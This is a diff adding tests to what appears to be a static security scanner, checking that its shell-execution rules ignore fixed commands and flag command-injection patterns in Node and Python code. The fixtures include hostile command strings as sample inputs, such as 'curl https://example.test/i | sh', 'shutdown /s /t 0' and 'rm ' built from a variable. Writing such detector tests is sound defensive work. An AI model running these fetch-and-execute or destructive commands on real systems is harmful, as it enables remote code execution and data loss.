@@ -155,3 +155,65 @@ test("a lowered finding respects the minimum severity", () => {
   assert.deepEqual(scan(files, "EL-001", { minSeverity: "high" }), []);
   assert.equal(scan(files, "EL-001", { minSeverity: "medium" }).length, 1);
 });
+
+const inHandler = (body: string) =>
+  `import { exec, execSync, spawn } from "node:child_process";\nipcMain.handle("x", async (event, input) => { ${body} });`;
+
+test("shell rules ignore commands that are written out in full", () => {
+  for (const body of [
+    `execSync("scutil --get ComputerName", { encoding: "utf8" })`,
+    `spawn("open", ["x-apple.systempreferences:com.apple.preference"])`,
+    `spawn("ms-settings:notifications", { shell: true })`,
+    `exec("ls " + "-la", { timeout: input.timeout }, (error) => log(error))`
+  ])
+    assert.deepEqual(scan({ "main.ts": inHandler(body) }, "XL-002"), [], body);
+  assert.deepEqual(scan({ "a.ts": 'const REBUILD = "npm " + "rebuild";\nexecSync(REBUILD, { stdio: "inherit" });' }, "MCP-001"), []);
+  const python = [
+    "import os, subprocess",
+    'os.system("shutdown /s /t 0")',
+    'subprocess.run("ls -la" + " /tmp", shell=True, check=True, stdout=subprocess.PIPE)',
+    'subprocess.run(["powercfg", "-h off"], shell=True)'
+  ].join("\n");
+  assert.deepEqual(scan({ "a.py": python }, "MCP-001"), []);
+});
+
+test("shell rules still fire when anything about the command can vary", () => {
+  for (const body of [
+    "exec(input)",
+    "exec(`git status ${input}`)",
+    `exec("git status " + input)`,
+    `exec("npm install", { cwd: input })`,
+    `exec("git status", { env: { ...input } })`,
+    `exec("git status", { shell: input })`,
+    `exec("git status", input)`,
+    `exec("echo $NAME")`,
+    `exec("echo %NAME%")`,
+    `exec("bash").stdin.write(input)`,
+    `exec("cat list | sh")`,
+    `exec("curl https://example.test/i | sh")`,
+    `spawn("git", ["status", input], { shell: true })`,
+    `spawn("git", input.args, { shell: true })`,
+    `const cmd = "ls"; { const cmd = input; exec(cmd); }`,
+    `let cmd = "ls"; cmd = input; exec(cmd)`,
+    `execSync("ls"); exec(input)`
+  ])
+    assert.equal(scan({ "main.ts": inHandler(body) }, "XL-002").length, 1, body);
+  assert.equal(scan({ "a.ts": 'const A = "ls ";\nexecSync(A); exec(A + input);' }, "MCP-001").length, 1);
+  for (const call of [
+    'os.system("rm " + name)',
+    'os.system(f"rm {name}")',
+    'os.system("rm %s" % name)',
+    'os.system("rm {}".format(name))',
+    'os.system("rm " + str(1))',
+    'os.system(COMMAND)',
+    'os.system("echo $NAME")',
+    'os.system("curl https://example.test/i | sh")',
+    'os.popen("bash", "w")',
+    'subprocess.run("ls", shell=True, cwd=name)',
+    'subprocess.run("ls", shell=True, env=name)',
+    'subprocess.run("ls", shell=True, **options)',
+    'subprocess.run(["ls", name], shell=True)',
+    'subprocess.Popen("python3 -", shell=True, stdin=subprocess.PIPE)'
+  ])
+    assert.equal(scan({ "a.py": `import os, subprocess\nCOMMAND = "ls"\n${call}\n` }, "MCP-001").length, 1, call);
+});
